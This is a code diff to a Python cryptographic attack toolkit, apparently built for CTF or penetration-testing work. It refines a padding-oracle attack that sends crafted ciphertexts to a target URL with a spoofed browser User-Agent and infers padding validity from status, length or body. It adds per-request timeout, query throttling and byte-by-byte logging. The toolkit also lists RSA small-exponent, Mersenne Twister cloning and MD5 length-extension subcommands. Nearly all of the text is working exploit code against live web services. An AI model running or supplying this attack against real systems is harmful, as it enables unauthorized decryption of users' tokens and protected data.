@@ -153,23 +153,37 @@ def padding_oracle_decrypt(ct: bytes, bs: int, oracle, log=None):
             "unpadded_hex": clean.hex(), "unpadded": clean.decode("utf-8", "replace"), "queries": queries}
 
 def padding_oracle(args):
+    import time
     url = args.url; token = bytearray.fromhex(args.token); bs = args.block
     param = args.token_param or "ct"; mode = args.mode or "status"; match = args.match or ""
+    timeout = max(1, int(getattr(args, "timeout", 8)))
+    delay = max(0.0, float(getattr(args, "delay", 0.0) or 0.0))
+    do_log = bool(getattr(args, "log", False))
     def valid(ct):
+        ok = False
         try:
             req = urllib.request.Request(url + ("&" if "?" in url else "?") + param + "=" + ct.hex(), headers={"User-Agent": "Mozilla/5.0"})
-            with urllib.request.urlopen(req, timeout=8) as r:
+            with urllib.request.urlopen(req, timeout=timeout) as r:
                 body = r.read().decode("utf-8", "replace"); status = r.getcode(); ln = len(body)
+            if mode == "status": ok = status == int(match or 200)
+            elif mode == "length": ok = ln == int(match)
+            elif mode == "body": ok = (match in body) if match else False
+            else: ok = (match in body) if match else ("error" not in body.lower())
         except urllib.error.HTTPError as e:
-            body = e.read().decode("utf-8", "replace"); status = e.code; ln = len(body)
+            try: body = e.read().decode("utf-8", "replace")
+            except Exception: body = ""
+            status = e.code; ln = len(body)
+            if mode == "status": ok = status == int(match or 200)
+            elif mode == "length": ok = ln == int(match)
+            elif mode == "body": ok = (match in body) if match else False
+            else: ok = (match in body) if match else ("error" not in body.lower())
         except Exception:
-            return False
-        if mode == "status": return status == int(match or 200)
-        if mode == "length": return ln == int(match)
-        if mode == "body": return match in body if match else False
-        return (match in body) if match else ("error" not in body.lower())
-    res = padding_oracle_decrypt(bytes(token), bs, valid, log=(lambda msg: print(msg, file=sys.stderr)))
-    res["url"] = url; res["block"] = bs
+            ok = False
+        finally:
+            if delay: time.sleep(delay)
+        return ok
+    res = padding_oracle_decrypt(bytes(token), bs, valid, log=(lambda msg: print(msg, file=sys.stderr)) if do_log else None)
+    res["url"] = url; res["block"] = bs; res["timeout"] = timeout; res["delay"] = delay
     return res
 
 def selftest():
@@ -220,7 +234,7 @@ def main():
     p = sub.add_parser("rsa-small-e"); p.add_argument("--n", required=True); p.add_argument("--c", required=True); p.add_argument("--e", default="3")
     p = sub.add_parser("mt19937-clone"); p.add_argument("--outputs", nargs="+", required=True); p.add_argument("--count", type=int, default=5)
     p = sub.add_parser("md5-length-extend"); p.add_argument("--orig", required=True); p.add_argument("--orig-len", type=int, required=True); p.add_argument("--append", required=True)
-    p = sub.add_parser("padding-oracle"); p.add_argument("--url", required=True); p.add_argument("--token", required=True); p.add_argument("--token-param", default="ct"); p.add_argument("--block", type=int, default=16); p.add_argument("--mode", default="status"); p.add_argument("--match", default="")
+    p = sub.add_parser("padding-oracle"); p.add_argument("--url", required=True); p.add_argument("--token", required=True); p.add_argument("--token-param", default="ct"); p.add_argument("--block", type=int, default=16); p.add_argument("--mode", default="status"); p.add_argument("--match", default=""); p.add_argument("--timeout", type=int, default=8, help="per-request timeout seconds (default 8)"); p.add_argument("--delay", type=float, default=0.0, help="delay seconds after each oracle query (default 0)"); p.add_argument("--log", action="store_true", help="log each recovered byte to stderr")
     sub.add_parser("selftest")
     a = ap.parse_args()
     if a.mode == "ecb-detect": res = ecb_detect(parse_bytes(a.file or a.hex or ""), a.block)
